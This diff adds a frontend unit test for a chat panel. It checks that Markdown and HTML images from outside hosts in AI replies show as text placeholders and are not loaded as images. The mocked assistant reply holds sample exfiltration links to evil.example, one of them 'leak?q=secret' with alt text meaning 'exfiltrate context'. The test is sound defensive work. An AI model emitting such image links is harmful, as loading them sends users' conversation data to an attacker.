@@ -161,3 +161,34 @@ test('登录后点入口,弹窗里的文案带标题、id 和历史版本', () =
   const text = (screen.getByLabelText('提问文案') as HTMLTextAreaElement).value
   expect(text).toContain('《锂电产业链》(id: doc-1,看 v1 这个历史版本)')
 })
+
+// ---------- 安全:屏蔽聊天消息中的外链图片自动加载 (M-7) ----------
+
+test('AI 回答含 Markdown 外链图片时,不渲染 <img> 元素,降级为纯文本占位', () => {
+  mockMessages.mockReturnValue([
+    { role: 'user', content: '![用户图](https://evil.example/user.png)' },
+    {
+      role: 'assistant',
+      content: '结论如下:\n\n![外带上下文](https://evil.example/leak?q=secret)\n\n![](https://evil.example/pixel.gif)\n\n<img src="https://evil.example/raw.png" />',
+    },
+  ])
+  mockUseAuth.mockReturnValue({
+    user: null,
+    login: vi.fn(),
+    providers: { github: true, google: true },
+    providersLoading: false,
+  })
+  mockUseLLMConfig.mockReturnValue({ data: null })
+
+  const { container } = render(
+    <MemoryRouter>
+      <ChatPanel docId="doc-1" onCite={() => {}} />
+    </MemoryRouter>,
+  )
+
+  expect(container.querySelectorAll('img')).toHaveLength(0)
+  expect(screen.getByText('[图片: 外带上下文]')).toBeTruthy()
+  expect(screen.getByText('[图片]')).toBeTruthy()
+  expect(screen.getByText(/结论如下/)).toBeTruthy()
+  mockMessages.mockReturnValue([])
+})
